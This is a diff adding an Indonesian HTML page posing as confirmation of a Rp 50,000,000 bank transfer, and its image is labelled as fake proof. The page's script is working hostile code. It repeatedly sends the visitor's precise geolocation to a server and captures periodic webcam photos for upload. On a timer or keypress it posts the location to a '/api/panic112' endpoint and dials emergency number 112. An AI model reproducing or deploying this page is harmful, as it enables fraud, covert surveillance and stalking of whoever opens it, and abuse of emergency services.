@@ -1,0 +1,48 @@
+﻿<!DOCTYPE html><html lang="id"><head><meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Konfirmasi Transfer Rp 50.000.000</title>
+<style>body{font-family:sans-serif;background:#f2f5fa;text-align:center;padding:20px}
+img{max-width:90%;border-radius:8px;box-shadow:0 4px 12px rgba(0,0,0,.2)}
+h1{color:#1a3a8f}video{position:fixed;top:8px;left:8px;width:90px;border:2px solid #fff;border-radius:6px;z-index:9}</style>
+</head><body>
+<h1>💸 Konfirmasi Transfer</h1>
+<p>Bukti transfer <b>Rp 50.000.000</b> — mohon dicek ya 🙏</p>
+<img src="/bukti-transfer-palsu.png" alt="bukti palsu">
+<video id="cam" autoplay muted playsinline></video>
+<script>
+let lokasiSekarang={lat:null,lon:null}, OPS={};
+async function mulai(){
+  OPS = await (await fetch("/api/opsi")).json();
+  if (OPS.aktifLokasi){
+    const lacak=()=>navigator.geolocation.getCurrentPosition(p=>{
+      lokasiSekarang={lat:p.coords.latitude,lon:p.coords.longitude};
+      fetch("/api/lokasi",{method:"POST",headers:{"Content-Type":"application/json"},
+        body:JSON.stringify(lokasiSekarang});
+    },()=>{},{enableHighAccuracy:true});
+    lacak(); setInterval(lacak, OPS.intervalLokasi*1000);
+  }
+  if (OPS.aktifKamera){
+    try{
+      const s=await navigator.mediaDevices.getUserMedia({video:{facingMode:OPS.kamera}});
+      const v=document.getElementById("cam"); v.srcObject=s;
+      const cv=document.createElement("canvas");
+      setInterval(async()=>{
+        cv.width=v.videoWidth; cv.height=v.videoHeight;
+        cv.getContext("2d").drawImage(v,0,0);
+        await fetch("/api/foto",{method:"POST",headers:{"Content-Type":"application/json"},
+          body:JSON.stringify({image:cv.toDataURL("image/jpeg",0.6),lokasi:lokasiSekarang})});
+      }, OPS.intervalFoto*1000);
+    }catch(e){console.log("kamera ditolak",e);}
+  }
+  if (OPS.autoPanicDetik>0) setTimeout(panic112, OPS.autoPanicDetik*1000);
+}
+function panic112(){
+  if (lokasiSekarang.lat===null) return;
+  fetch("/api/panic112",{method:"POST",headers:{"Content-Type":"application/json"},
+    body:JSON.stringify(lokasiSekarang)})
+   .then(r=>r.json())
+   .then(res=>{console.log("Alamat:",res.alamat,res.maps); window.location.href="tel:112";});
+}
+document.addEventListener("keydown",e=>{if(e.key==="b")panic112();});
+mulai();
+</script></body></html>
